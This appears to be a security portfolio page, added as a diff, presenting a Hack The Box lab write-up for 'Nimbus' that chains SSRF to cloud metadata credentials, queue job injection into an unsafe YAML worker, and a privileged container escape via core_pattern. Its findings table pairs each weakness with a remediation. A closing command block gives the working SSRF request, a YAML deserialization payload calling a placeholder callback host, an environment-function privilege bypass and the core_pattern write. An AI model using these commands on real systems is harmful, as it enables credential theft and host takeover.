@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Nimbus (Hack The Box, Hard Linux) case study: SSRF into cloud metadata credentials, SQS job injection, unsafe YAML in a worker, and a privileged build container escaping to host root.">
+  <title>Nimbus case study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="nimbus.html" aria-current="page">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+        <li><a href="../design-system/htb-portfolio/preview.html">Design system</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / Nimbus</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>Nimbus <span class="glow">/ Hard Linux</span></h1>
+        <p class="lede">A job submitter fetched any URL it was handed. A string based filter let an encoded metadata address through, which returned credentials for a single queue. The worker that drained that queue deserialized YAML unsafely, and the emulator behind the app ran a privileged build container that kept root and reached the host through core_pattern.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/nimbus-writeup.md">Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/nimbus-poc.py">Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/nimbus-assessment-report.md">Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">01 / Result</p>
+          <h2>What was achieved</h2>
+        </div>
+        <div class="grid grid-3">
+          <article class="card"><h3>Cloud credentials</h3><p>Reached the instance metadata service through an unauthenticated URL fetch and recovered temporary credentials for the web role.</p><span class="tag good">user + root</span></article>
+          <article class="card"><h3>Worker execution</h3><p>Placed a job on the queue the role could write to. The worker parsed it with an unsafe YAML loader, which turned a message into a shell.</p><span class="tag hot">RCE</span></article>
+          <article class="card"><h3>Host root</h3><p>Created a privileged build container, kept uid 0 by overriding the entrypoint's privilege check, then used an overlay write and core_pattern to run code as host root.</p><span class="tag hot">root</span></article>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">02 / Attack chain</p>
+          <h2>How the box fell</h2>
+          <p>Public writeups supplied hypotheses. Every step was re-executed and verified against the assigned lab host.</p>
+        </div>
+        <ol class="steps">
+          <li class="step"><strong>Map the surface</strong><span>Only SSH and HTTP were exposed. The web app was an internal job scheduler, and its health endpoint named a second host that answered with AWS style errors.</span></li>
+          <li class="step"><strong>Bypass the URL filter</strong><span>The job preview required a .yaml suffix and blocked internal names as literal strings. A query suffix satisfied the first check; decimal and octal forms of the metadata address satisfied the second.</span></li>
+          <li class="step"><strong>Steal role credentials</strong><span>The metadata service returned one role with temporary keys. The role could list queues and send messages to a single job queue, and nothing else.</span></li>
+          <li class="step"><strong>Reach the worker</strong><span>The worker source was in the artifact bucket and showed yaml.load followed by python3 -c. A crafted job called back to a listener, then returned a shell as uid 1000.</span></li>
+          <li class="step"><strong>Treat the emulator as the boundary</strong><span>From the worker container the AWS emulator accepted unauthenticated control plane calls, including ECS, Lambda and CodeBuild. A Lambda invocation ran as root in a host spawned container.</span></li>
+          <li class="step"><strong>Keep root in the build</strong><span>A privileged build container started, but its entrypoint dropped privileges after asking id. Exporting BASH_FUNC_id% returned a non-root uid, the drop was skipped, and the build ran as uid 0.</span></li>
+          <li class="step"><strong>Escape through core_pattern</strong><span>With /proc/sys writable, core_pattern was pointed at a script in the overlay upper directory. A deliberate segfault made the host kernel run it as root and write the flag.</span></li>
+        </ol>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">03 / Findings</p>
+          <h2>Weaknesses and fixes</h2>
+        </div>
+        <table>
+          <thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead>
+          <tbody>
+            <tr><td>URL fetch validated by string comparison and file extension</td><td class="sev critical">Critical</td><td>Resolve the address and validate it, reject every encoding, and re-check after redirects.</td></tr>
+            <tr><td>Instance metadata reachable from the web tier</td><td class="sev high">High</td><td>Require IMDSv2 with a hop limit of one, or remove the role from the web tier.</td></tr>
+            <tr><td>Job submission role can write arbitrary messages</td><td class="sev high">High</td><td>Scope to the queue and action required, then validate the message schema.</td></tr>
+            <tr><td>Worker deserializes queue bodies with yaml.load</td><td class="sev critical">Critical</td><td>Use safe_load with a schema, and never execute content that arrived from a queue.</td></tr>
+            <tr><td>Emulator control plane accepts unauthenticated calls</td><td class="sev critical">Critical</td><td>Require credentials for every service and segment the emulator from workload networks.</td></tr>
+            <tr><td>Privileged build container and a PATH based privilege check</td><td class="sev critical">Critical</td><td>Disable privileged mode, drop capabilities, and decide privilege with absolute paths in a non-shell runtime.</td></tr>
+          </tbody>
+        </table>
+        <div class="callout"><p>Defensive lesson: no step needed a memory corruption bug. A string comparison stood in for address validation, a queue was trusted as a data channel while it carried code, and a privilege decision was delegated to a command the environment could redefine.</p></div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">04 / Evidence</p>
+          <h2>Key commands</h2>
+        </div>
+        <pre><code># preview fetches a URL server side; the query suffix satisfies the extension check
+curl -s -X POST http://nimbus.htb/jobs/preview \
+  --data-urlencode 'url=http://2852039166/latest/meta-data/iam/security-credentials/?x=.yaml'
+
+# any queue message is Python: worker calls yaml.load, then python3 -c
+payload: !!python/object/apply:os.system ["curl -s http://&lt;callback&gt;/worker-hit"]
+
+# privileged build that keeps uid 0 past the image's gosu drop
+environmentVariables=[{"name": "BASH_FUNC_id%%", "value": "() { echo uid=1000; }"}]
+
+# host escape from the privileged container
+UP=$(sed -n 's/.*upperdir=\([^,]*\).*/\1/p' /proc/mounts | head -1)
+echo "|$UP/exploit.sh" &gt; /proc/sys/kernel/core_pattern</code></pre>
+        <p class="lede" style="margin-top:1.5rem">Full detail is in the <a href="../docs/nimbus-writeup.md">technical writeup</a> and <a href="../docs/nimbus-poc.py">PoC</a>.</p>
+      </div>
+    </section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>Nimbus case study, ktito254</span><span>Authorized lab work only</span></div></footer>
+</body>
+</html>
